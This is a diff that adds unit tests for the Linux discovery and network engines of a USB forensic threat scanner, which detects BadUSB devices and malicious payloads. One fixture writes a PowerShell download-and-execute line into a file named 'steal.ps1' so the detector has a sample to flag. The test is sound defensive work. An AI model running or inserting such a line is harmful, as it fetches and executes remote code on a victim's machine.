@@ -20,10 +20,11 @@ from scanner.core.device import USBDevice
 from scanner.core.risk import RiskEngine
 from scanner.core.pipeline import ScanPipeline
 from scanner.core.case_manager import CaseManager
-from scanner.engines.baseline import BehavioralBaseline, WindowsDiscovery
+from scanner.engines.baseline import BehavioralBaseline, WindowsDiscovery, LinuxDiscovery
 from scanner.engines.forensics import FileForensics
 from scanner.engines.hid_monitor import KeystrokeBurstDetector
 from scanner.engines.id_lookup import USBIDLookup
+from scanner.engines.network import NetworkIntelEngine
 from scanner.engines.payload import PayloadDetector
 from scanner.rules.engine import ThreatRuleEngine
 from scanner.ui.renderer import Renderer
@@ -481,6 +482,130 @@ class TestUpgradedDetectors(unittest.TestCase):
             alert = det.record_timestamp(20.0 + i * 0.005)
         self.assertIsNotNone(alert)
         self.assertGreater(alert["keys_per_sec"], 100.0)
+
+
+# 9. LINUX DISCOVERY & CROSS-PLATFORM ENGINE TESTS
+
+class TestLinuxDiscoveryAndEngines(unittest.TestCase):
+
+    def test_linux_sysfs_classifies_compound_badusb_and_network(self):
+        import glob as _glob
+        ld = LinuxDiscovery()
+        with tempfile.TemporaryDirectory() as tmpdir:
+            # Compound BadUSB node 1-1 (use Windows-safe dir names and map via glob)
+            p1 = os.path.join(tmpdir, "1-1")
+            p1_i0 = os.path.join(p1, "iface0")
+            p1_i1 = os.path.join(p1, "iface1")
+            os.makedirs(p1_i0)
+            os.makedirs(p1_i1)
+            for k, v in [("idVendor", "2e8a"), ("idProduct", "0005"), ("serial", "PICO123"), ("manufacturer", "Raspberry Pi"), ("product", "Pico")]:
+                with open(os.path.join(p1, k), "w", encoding="utf-8") as f:
+                    f.write(v)
+            with open(os.path.join(p1_i0, "bInterfaceClass"), "w") as f: f.write("03")
+            with open(os.path.join(p1_i0, "bInterfaceProtocol"), "w") as f: f.write("01")
+            with open(os.path.join(p1_i1, "bInterfaceClass"), "w") as f: f.write("08")
+
+            # USB Network Adapter node 1-2
+            p2 = os.path.join(tmpdir, "1-2")
+            p2_i0 = os.path.join(p2, "iface0")
+            os.makedirs(os.path.join(p2_i0, "net", "usb0"))
+            for k, v in [("idVendor", "0bda"), ("idProduct", "8153"), ("serial", "NET123")]:
+                with open(os.path.join(p2, k), "w", encoding="utf-8") as f:
+                    f.write(v)
+            with open(os.path.join(p2_i0, "bInterfaceClass"), "w") as f: f.write("02")
+
+            real_glob = _glob.glob
+            def _fake_glob(pattern):
+                if pattern.endswith("1-1:*"):
+                    return [p1_i0, p1_i1]
+                if pattern.endswith("1-2:*"):
+                    return [p2_i0]
+                return real_glob(pattern)
+
+            with patch("glob.glob", side_effect=_fake_glob):
+                devs = ld._scan_sysfs(sysfs_root=tmpdir)
+            self.assertEqual(len(devs), 2)
+            pico = [d for d in devs if d.serial_number == "PICO123"][0]
+            self.assertIn("badusb_alert", pico.properties)
+            self.assertTrue(pico.properties.get("microcontroller_vid"))
+            self.assertIsNotNone(pico.last_connect)
+
+            net = [d for d in devs if d.serial_number == "NET123"][0]
+            self.assertEqual(net.device_class, "Network Adapter")
+            self.assertEqual(net.device_type, "Network Adapter")
+
+    def test_linux_lsblk_mount_resolution_and_posix_payload_scan(self):
+        ld = LinuxDiscovery()
+        with tempfile.TemporaryDirectory() as mount_dir:
+            with open(os.path.join(mount_dir, "steal.ps1"), "w", encoding="utf-8") as f:
+                f.write("Invoke-Expression (DownloadString 'http://x')")
+
+            d = _make_device(vendor_id="0781", product_id="5583", serial_number="SD1234", device_type="Storage")
+            ld._apply_lsblk_json({
+                "blockdevices": [{
+                    "name": "sdb",
+                    "tran": "usb",
+                    "serial": "SD1234",
+                    "model": "Ultra",
+                    "size": 16000000000,
+                    "children": [{
+                        "name": "sdb1",
+                        "mountpoints": [mount_dir],
+                        "fstype": "vfat",
+                        "partflags": "0x80",
+                    }],
+                }]
+            }, [d])
+            self.assertEqual(d.drive_letter, mount_dir)
+            self.assertEqual(d.file_system, "vfat")
+            self.assertTrue(d.is_bootable)
+            self.assertEqual(PayloadDetector._normalize_mount_root("/media/user/USB"), "/media/user/USB")
+
+            pd = PayloadDetector()
+            pd.process(d)
+            self.assertTrue(any("steal.ps1" in str(a) for a in d.payload_alerts))
+
+    def test_linux_kernel_log_parser_reconstructs_timeline(self):
+        ld = LinuxDiscovery()
+        lines = [
+            "2026-12-15T10:00:01+00:00 host kernel: usb 1-2: New USB device found, idVendor=0951, idProduct=1665, bcdDevice= 1.00",
+            "2026-12-15T10:00:01+00:00 host kernel: usb 1-2: Product: DataTraveler 2.0",
+            "2026-12-15T10:00:01+00:00 host kernel: usb 1-2: Manufacturer: Kingston",
+            "2026-12-15T10:00:01+00:00 host kernel: usb 1-2: SerialNumber: 60A44C41",
+            "2026-12-15T10:05:00+00:00 host kernel: usb 1-2: USB disconnect, device number 4",
+        ]
+        devs = ld._parse_kernel_logs(lines)
+        self.assertEqual(len(devs), 1)
+        d = devs[0]
+        self.assertEqual(d.vendor_id, "0951")
+        self.assertEqual(d.serial_number, "60A44C41")
+        self.assertIsNotNone(d.first_connect)
+        self.assertIsNotNone(d.last_removed)
+        events = [e["event"] for e in d.properties.get("timeline", [])]
+        self.assertTrue(any("FIRST_CONNECT" in ev for ev in events))
+        self.assertTrue(any("REMOVED" in ev for ev in events))
+
+    def test_linux_recently_used_xbel_correlation(self):
+        ld = LinuxDiscovery()
+        with tempfile.NamedTemporaryFile(suffix=".xbel", delete=False, mode="w", encoding="utf-8") as f:
+            f.write('<xbel><bookmark href="file:///media/user/USB/secret%20doc.pdf"/></xbel>')
+            xbel_path = f.name
+        try:
+            d = _make_device(drive_letter="/media/user/USB", device_type="Storage")
+            ld._scan_recently_used([d], xbel_paths=[xbel_path])
+            self.assertIn("/media/user/USB/secret doc.pdf", d.properties.get("recent_files", []))
+        finally:
+            os.unlink(xbel_path)
+
+    def test_linux_network_interface_lookup(self):
+        net_eng = NetworkIntelEngine()
+        with tempfile.TemporaryDirectory() as tmpdir:
+            iface_dev = os.path.join(tmpdir, "usb0", "device")
+            os.makedirs(iface_dev)
+            with open(os.path.join(iface_dev, "idVendor"), "w") as f: f.write("0bda")
+            with open(os.path.join(iface_dev, "idProduct"), "w") as f: f.write("8153")
+            d = _make_device(vendor_id="0bda", product_id="8153", device_class="Network Adapter")
+            self.assertEqual(net_eng._find_associated_interface_linux(d, net_root=tmpdir), "usb0")
 
 
 if __name__ == "__main__":
